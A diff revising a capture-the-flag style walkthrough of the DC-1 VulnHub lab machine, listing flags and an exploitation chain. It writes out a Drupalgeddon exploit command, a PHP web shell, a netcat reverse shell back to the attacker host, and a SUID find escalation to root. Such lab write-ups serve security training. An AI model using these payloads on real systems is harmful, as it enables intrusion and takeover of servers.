@@ -1,37 +1,61 @@
-# DC-1 VulnHub Machine – Penetration Testing Walkthrough
+====================================================================
+DC-1 VulnHub Machine - Complete Walkthrough & Exploitation Notes
+====================================================================
 
-A simplified, step‑by‑step walkthrough of exploiting the DC-1 vulnerable machine (VulnHub).  
-**Goal:** Gain web admin access → execute code → reverse shell → privilege escalation → `root`.
+--- [1. Target Overview] ---
+* Target Name:  DC-1 (VulnHub)
+* Target IP:    192.168.75.129
+* OS:           Debian 7
+* CMS:          Drupal 7.x
+* Attacker IP:  192.168.75.128 (Kali Linux)
 
----
+--- [2. The Flag Checklist] ---
+* Flag 1: Web root directory (/var/www/flag1.txt)
+* Flag 2: Drupal Configuration file (/var/www/sites/default/settings.php)
+* Flag 3: MySQL Configuration area (/var/lib/mysql/debian-5.5.flag)
+* Flag 4: User Home directory (/home/flag4/flag4.txt)
+* Flag 5: The Final Flag (/root/thefinalflag.txt)
 
-## 🖥️ Environment
-| Role | IP | OS / Service |
-|------|----|--------------|
-| **Attacker (Kali)** | `192.168.75.128` | Kali Linux |
-| **Target (DC-1)** | `192.168.75.129` | Debian 7, Apache 2.2.22, PHP 5.4, Drupal 7.x |
+--- [3. Step-by-Step Exploitation Chain] ---
 
-**Objective:** `www-data` → `root`
+Step 1: Exploitation (CVE-2014-3704 "Drupalgeddon")
+--------------------------------------------------
+We leveraged an SQL Injection vulnerability in Drupal to inject an administrator 
+user without logging in first.
 
----
-
-## 🔑 Key Concepts (Simplified)
-
-| Term | Meaning | Why it matters in this lab |
-|------|----------|----------------------------|
-| `www-data` | Default Linux user that runs web servers (Apache/Nginx). | Exploiting the web app drops you here. Limited permissions, need privilege escalation. |
-| `SUID` (Set User ID) | A file permission that lets a binary run with its **owner’s** privileges (usually `root`). | If a SUID binary is misconfigured, `www-data` can execute it to gain root. |
-| `sudo` Misconfiguration | `sudo` allows authorized users to run programs as another user (typically `root`). | `sudo -l` revealed `www-data` could run `sudo -s` **without a password** → instant root. |
-| Reverse Shell | Target machine initiates a connection back to the attacker, delivering an interactive terminal. | Bypasses web UI limits and gives a stable command session. |
-| PTY (Pseudo‑Terminal) | Full‑featured terminal supporting job control, arrows, and background processes. | Basic netcat shells are “broken”; `pty.spawn()` upgrades them to a usable terminal. |
-
----
-
-## 🛠️ Step‑by‑Step Exploitation
-
-### ✅ Step 1: Initial Access (Drupalgeddon / CVE‑2014‑3704)
-The Drupal site has a known SQL injection vulnerability in the password reset module. A Python script injects a new admin account directly into the database.
-
-```bash
-# Generate new admin credentials
+Command:
 python3 drupalgeddon.py -t http://192.168.75.129/ -u testadmin -p testpass
+
+Step 2: Web Shell Execution
+---------------------------
+Logged into the admin panel, enabled the PHP Filter module, created a basic page,
+and injected our web shell in the body:
+
+<?php system($_GET['cmd']); ?>
+
+Step 3: Interactive Reverse Shell
+---------------------------------
+We started a listener on our Kali machine:
+nc -lvnp 4444
+
+Then we ran the following payload in the browser using the "cmd" parameter:
+nc -e /bin/bash 192.168.75.128 4444
+
+Once connected, we upgraded to a stable PTY terminal:
+python -c 'import pty; pty.spawn("/bin/bash")'
+
+Step 4: SUID Privilege Escalation
+---------------------------------
+We audited SUID binaries on the target:
+find / -perm -4000 -type f 2>/dev/null
+
+We discovered /usr/bin/find was running with root permissions. We exploited 
+this to escape to a root shell:
+find / -type f -name flag4.txt -exec "/bin/sh" \;
+
+This granted us UID 0 (root), allowing us to read the final flag file in the 
+/root directory.
+
+====================================================================
+EOF - Lab Completed Successfully.
+====================================================================
